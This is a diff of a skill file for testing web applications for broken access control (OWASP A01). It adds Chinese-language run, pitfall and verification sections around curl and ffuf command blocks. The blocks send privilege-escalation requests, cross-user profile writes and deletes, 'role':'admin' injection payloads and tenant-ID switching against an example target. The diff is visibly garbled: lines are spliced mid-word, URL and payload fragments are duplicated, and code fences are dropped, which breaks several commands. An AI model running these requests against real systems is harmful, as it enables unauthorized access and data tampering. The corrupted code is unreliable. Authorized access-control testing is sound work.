@@ -1,10 +1,6 @@
 ---
 name: testing-for-broken-access-control
-description: Systematically tests web applications and APIs for broken access control
-  (OWASP A01:2021), including privilege escalation, missing function-level checks, insecure
-  direct object references, and multi-tenant data leakage, using Burp Suite with the
-  Authorize extension. Use during authorized penetration tests or RBAC/multi-tenant
-  authorization audits.
+description: 破坏性访问控制检测：越权提权/功能级缺失/多租户越权（OWASP A01）。
 domain: cybersecurity
 subdomain: web-application-security
 tags:
@@ -17,6 +13,7 @@ tags:
 version: '1.0'
 author: mahipal
 license: Apache-2.0
+platforms: [linux, macos]
 nist_csf:
 - PR.PS-01
 - ID.RA-01
@@ -31,6 +28,9 @@ mitre_attack:
 ---
 
 # Testing for Broken Access Control
+
+> 原始 description（2026-12-16 六段契约迁移压缩至 ≤60 字符，原文保留）：Systematically tests web applications and APIs for broken access control (OWASP A01:2021), including privilege escalation, missing function-level checks, insecure direct object references, and multi-tenant data leakage, using Burp Suite with the Authorize extension. Use during authorized penetration tests or RBAC/multi-tenant authorization audits.
+
 
 ## When to Use
 
@@ -49,7 +49,19 @@ mitre_attack:
 - **curl/httpie**: For manual endpoint testing with different authentication contexts
 - **ffuf**: For discovering hidden endpoints that may lack access controls
 
-## Workflow
+## How to Run
+
+```bash
+BASE="https://example.com"            # 已授权目标
+USER_TOKEN="Bearer <regular user token>"
+# 1) 发现端点与角色矩阵（Procedure Step 1）
+# 2) 垂直越权快测：普通 user token 打管理端点
+curl --max-time 10 -s -o /dev/null -w "%{http_code}\n" -X GET \
+  -H "Authorization: $USER_TOKEN" "$BASE/admin/dashboard"
+# 3) 命中 200 后按 Procedure Step 3-6 系统化覆盖（垂直/水平/功能级/多租户）
+```
+
+## Procedure
 
 ### Step 1: Map All Endpoints and Create Access Control Matrix
 
@@ -117,7 +129,6 @@ Set up Burp Authorize extension for parallel role-based testing.
 
 Attempt to access higher-privilege functionality with lower-privilege accounts.
 
-```bash
 # Collect tokens for each role
 ADMIN_TOKEN="Bearer admin_jwt_here"
 MANAGER_TOKEN="Bearer manager_jwt_here"
@@ -139,7 +150,7 @@ for entry in "${ADMIN_ENDPOINTS[@]}"; do
   method=$(echo "$entry" | cut -d' ' -f1)
   endpoint=$(echo "$entry" | cut -d' ' -f2)
   echo -n "$method $endpoint (as user): "
-  status=$(curl -s -o /dev/null -w "%{http_code}" \
+  status=$(curl --max-time 10 -s -o /dev/null -w "%{http_code}" \
     -X "$method" \
     -H "Authorization: $USER_TOKEN" \
     -H "Content-Type: application/json" \
@@ -149,10 +160,11 @@ for entry in "${ADMIN_ENDPOINTS[@]}"; do
   else
     echo "OK ($status)"
   fi
+sleep 0.3  # 批量限速（六段契约迁移：批量循环休眠）
 done
 
 # Test with method override headers
-curl -s -o /dev/null -w "%{http_code}" \
+curl --max-time 10 -s -o /dev/null -w "%{http_code}" \
   -X POST \
   -H "Authorization: $USER_TOKEN" \
   -H "X-HTTP-Method-Override: DELETE" \
@@ -161,20 +173,17 @@ curl -s -o /dev/null -w "%{http_code}" \
 # Test with different HTTP methods
 for method in GET POST PUT PATCH DELETE OPTIONS HEAD; do
   echo -n "$method /admin/users: "
-  curl -s -o /dev/null -w "%{http_code}" \
+  curl --max-time 10 -s -o /dev/null -w "%{http_code}" \
     -X "$method" \
     -H "Authorization: $USER_TOKEN" \
     "https://target.example.com/admin/users"
   echo
+sleep 0.3  # 批量限速（六段契约迁移：批量循环休眠）
 done
-```
 
 ### Step 4: Test Horizontal Privilege Escalation
 
-Verify that users cannot access resources belonging to other users at the same privilege level.
-
-```bash
-# User A (ID: 101) testing access to User B's (ID: 102) resources
+Verify that users cannot access resources b# User A (ID: 101) testing access to User B's (ID: 102) resources
 USER_A_TOKEN="Bearer user_a_jwt"
 
 RESOURCES=(
@@ -188,7 +197,7 @@ RESOURCES=(
 
 for resource in "${RESOURCES[@]}"; do
   echo -n "GET $resource: "
-  response=$(curl -s -w "\n%{http_code}" \
+  response=$(curl --max-time 10 -s -w "\n%{http_code}" \
     -H "Authorization: $USER_A_TOKEN" \
     "https://target.example.com$resource")
   status=$(echo "$response" | tail -1)
@@ -198,27 +207,23 @@ for resource in "${RESOURCES[@]}"; do
   else
     echo "OK ($status)"
   fi
+sleep 0.3  # 批量限速（六段契约迁移：批量循环休眠）
 done
 
 # Test write operations across users
-curl -s -X PUT \
+curl --max-time 10 -s -X PUT \
   -H "Authorization: $USER_A_TOKEN" \
   -H "Content-Type: application/json" \
   -d '{"name":"Hacked","email":"hacked@evil.com"}' \
   "https://target.example.com/api/users/102/profile" -w "%{http_code}"
 
 # Test delete operations
-curl -s -X DELETE \
+curl --max-time 10 -s -X DELETE \
   -H "Authorization: $USER_A_TOKEN" \
-  "https://target.example.com/api/users/102/documents/1" -w "%{http_code}"
+  "https://target.example.com/api/users/102/documents/1" -w "%{http_code}"le.com/api/users/102/documents/1" -w "%{http_code}"
 ```
 
-### Step 5: Test Function-Level Access Control
-
-Verify that specific functions enforce authorization properly.
-
-```bash
-# Test unauthenticated access to protected endpoints
+### Step 5: Test Function-Level Acce# Test unauthenticated access to protected endpoints
 PROTECTED_ENDPOINTS=(
   "/api/user/profile"
   "/api/transactions"
@@ -229,13 +234,14 @@ PROTECTED_ENDPOINTS=(
 
 for endpoint in "${PROTECTED_ENDPOINTS[@]}"; do
   echo -n "No auth: GET $endpoint: "
-  curl -s -o /dev/null -w "%{http_code}" \
+  curl --max-time 10 -s -o /dev/null -w "%{http_code}" \
     "https://target.example.com$endpoint"
   echo
+sleep 0.3  # 批量限速（六段契约迁移：批量循环休眠）
 done
 
 # Test with expired/invalid tokens
-curl -s -o /dev/null -w "%{http_code}" \
+curl --max-time 10 -s -o /dev/null -w "%{http_code}" \
   -H "Authorization: Bearer invalid_token_here" \
   "https://target.example.com/api/user/profile"
 
@@ -244,16 +250,17 @@ curl -s -o /dev/null -w "%{http_code}" \
 # (requires JWT vulnerability - see JWT testing skill)
 
 # Test parameter-based role escalation
-curl -s -X PUT \
+curl --max-time 10 -s -X PUT \
   -H "Authorization: $USER_TOKEN" \
   -H "Content-Type: application/json" \
   -d '{"role":"admin","is_admin":true,"permissions":["admin","superuser"]}' \
   "https://target.example.com/api/users/101/profile"
 
 # Test registration with elevated role
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -d '{"email":"new@test.com","password":"Test123!","role":"admin"}' \
+  "https://target.example.com/api/auth/register"123!","role":"admin"}' \
   "https://target.example.com/api/auth/register"
 ```
 
@@ -266,19 +273,19 @@ Verify that tenant boundaries are enforced in multi-tenant applications.
 TENANT_A_TOKEN="Bearer tenant_a_user_jwt"
 
 # Direct tenant resource access
-curl -s -H "Authorization: $TENANT_A_TOKEN" \
+curl --max-time 10 -s -H "Authorization: $TENANT_A_TOKEN" \
   "https://target.example.com/api/organizations/tenant-b-id/users" | jq .
 
-curl -s -H "Authorization: $TENANT_A_TOKEN" \
+curl --max-time 10 -s -H "Authorization: $TENANT_A_TOKEN" \
   "https://target.example.com/api/organizations/tenant-b-id/settings" | jq .
 
 # Test tenant switching via header
-curl -s -H "Authorization: $TENANT_A_TOKEN" \
+curl --max-time 10 -s -H "Authorization: $TENANT_A_TOKEN" \
   -H "X-Tenant-ID: tenant-b-id" \
   "https://target.example.com/api/users" | jq .
 
 # Test tenant ID in request body
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Authorization: $TENANT_A_TOKEN" \
   -H "Content-Type: application/json" \
   -d '{"tenant_id":"tenant-b-id","query":"SELECT * FROM users"}' \
@@ -290,6 +297,24 @@ ffuf -u "https://target.example.com/api/organizations/FUZZ" \
   -H "Authorization: $TENANT_A_TOKEN" \
   -mc 200 -t 10 -rate 20
 ```
+
+## Pitfalls
+
+- Authorize 绿灯 ≠ 安全：两角色响应长度不同但内容等价（时间戳/噪声字段）时会被标绿；每条结论人工比对响应体后落笔。
+- 隐藏端点不在角色矩阵中就不会被测：先做穷举发现（ffuf/目录爆破）再补矩阵，矩阵完整性决定测试覆盖度。
+- `X-HTTP-Method-Override` 等方法覆盖头可绕过方法级检查：主方法被拒后必测覆盖头与替代方法。
+- 前端隐藏菜单不构成访问控制：所有结论以低权 token 实测响应为准，禁止以 UI 是否可见定性。
+- 多租户测试（X-Tenant-ID/tenant_id 注入）会写入审计日志并可能触发告警：确认在授权范围内并留痕。
+- 注册接口的 role 注入只在开放注册场景适用；关闭注册的系统改测邀请/资料更新路径的同类问题。
+
+## Verification
+
+- 垂直越权判定：user token 访问 admin 端点返回 200 且 body 含管理数据结构（用户列表/设置项）——302 登录页或通用模板不算。
+- 水平越权判定：A 的 token 访问 B 的资源返回 200 且 body 含 B 特有标识（B 的 ID/邮箱）；空壳响应不算。
+- 多租户隔离判定：替换 X-Tenant-ID 后返回 tenant-b 的数据行（字段值属于 tenant-b）；仅状态码变化不算。
+- 角色注入判定：注册/资料更新携带 `role":"admin"` 后，GET /me 或 JWT claims 显示 role=admin 且能成功访问一个 admin-only 端点。
+- 掩蔽拒绝区分：合法拒绝（403 + 权限错误结构）与防枚举 404 分别记录，不混为"已加固"。
+- 全部 finding 过 evidence_gate 复核（token 级证据），状态标注 Observed/Inferred/Confirmed/Not tested。
 
 ## Key Concepts
 
